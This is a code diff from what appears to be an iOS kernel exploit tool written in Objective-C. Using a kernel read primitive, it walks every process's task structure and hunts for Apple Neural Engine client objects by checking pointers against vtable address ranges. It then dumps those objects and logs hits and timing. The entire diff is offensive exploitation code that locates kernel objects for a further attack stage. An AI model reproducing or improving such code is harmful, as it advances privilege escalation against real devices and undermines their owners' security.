@@ -2461,22 +2461,55 @@ typedef struct {
             (unsigned long)vis.count]];
         free(vis.objs);
     }
-    if (!uc && !chaseSlots && !chaseResources.count) {
+    // beta99: ALL-PROC vtable-region scan. The old fallback had the same
+    // guard disease as the aned task scan (!chaseSlots -> never ran) AND
+    // was too heavy (2-hop dive per candidate x 300 procs = 5.7 s).
+    // Lightweight: per proc, scan task+0..0x180; for each plausible
+    // child read +0/+0x18 and vtreg-check only (~150 reads/proc, ~120 ms
+    // total). On a hit, dump + run the heavy dive on that task.
+    if (!uc) {
         [self routeBCrumb:[NSString stringWithFormat:
-            @"ROUTE-B %@ fallback: task-scanning all procs", tag]];
+            @"ROUTE-B %@ XTASK: vtable-region scan all procs", tag]];
         entry = [self routeBReadStrip:head + kRouteBProcListOff];
         NSUInteger scanned = 0;
-        while (entry && entry != head && scanned < 4096) {
+        BOOL xtaskDone = NO;
+        while (entry && entry != head && scanned < 4096 && !xtaskDone) {
             uint64_t task =
-                [self routeBReadStrip:entry + kRouteBProcTaskOff];
+                [self routeBReadStripTolerant:entry + kRouteBProcTaskOff
+                                       anchor:entry];
             if (RouteBPointerPlausible(task)) {
                 scanned += 1;
-                uc = [self routeBScanTaskForANEClient:task tag:tag verbose:(scanned <= 20)];
-                if (uc) {
-                    [self emit:[NSString stringWithFormat:
-                        @"ROUTE-B %@ fallback HIT proc=%@ (scanned %lu)",
-                        tag, KRWHex64(entry), (unsigned long)scanned]];
-                    break;
+                for (size_t off = 0; off <= 0x180; off += 8) {
+                    uint64_t p =
+                        [self routeBReadStripTolerant:task + off
+                                               anchor:task];
+                    if (!RouteBPointerPlausible(p)) continue;
+                    uint64_t v0 = 0, v18 = 0;
+                    [self routeBReadQword:p value:&v0];
+                    [self routeBReadQword:p + 0x18 value:&v18];
+                    if (RouteBANEVtableRegion(v0, self.slide) ||
+                        RouteBANEVtableRegion(v18, self.slide)) {
+                        [self emit:[NSString stringWithFormat:
+                            @"ROUTE-B %@ XTASK HIT proc#%lu task=%@ "
+                            @"off=0x%02zx obj=%@ v0=%@ v18=%@",
+                            tag, (unsigned long)scanned, KRWHex64(task),
+                            off, KRWHex64(p), KRWHex64(v0),
+                            KRWHex64(v18)]];
+                        for (size_t j = 0; j < 8; j += 1) {
+                            uint64_t hw = 0;
+                            [self routeBReadQword:p + j * 8 value:&hw];
+                            if (hw)
+                                [self emit:[NSString stringWithFormat:
+                                    @"ROUTE-B %@ XTASK obj +%02zx=%@", tag,
+                                    j * 8, KRWHex64(hw)]];
+                        }
+                        uc = [self routeBScanTaskForANEClient:task
+                                                           tag:tag
+                                                       verbose:YES];
+                        if (!uc) uc = p;
+                        xtaskDone = YES;
+                        break;
+                    }
                 }
             }
             uint64_t next = [self routeBNextProc:entry head:head tag:tag];
@@ -2484,11 +2517,14 @@ typedef struct {
             entry = next;
             if (BulkElapsedMilliseconds(passStart) > 8000) {
                 [self emit:[NSString stringWithFormat:
-                    @"ROUTE-B %@ fallback budget exhausted (%lu scanned)",
+                    @"ROUTE-B %@ XTASK budget exhausted (%lu scanned)",
                     tag, (unsigned long)scanned]];
                 break;
             }
         }
+        [self routeBCrumb:[NSString stringWithFormat:
+            @"ROUTE-B %@ XTASK done scanned=%lu uc=%@", tag,
+            (unsigned long)scanned, uc ? KRWHex64(uc) : @"(none)"]];
     }
     if (!uc && !chaseSlots && !chaseResources.count) {
         [self routeBCrumb:[NSString stringWithFormat:
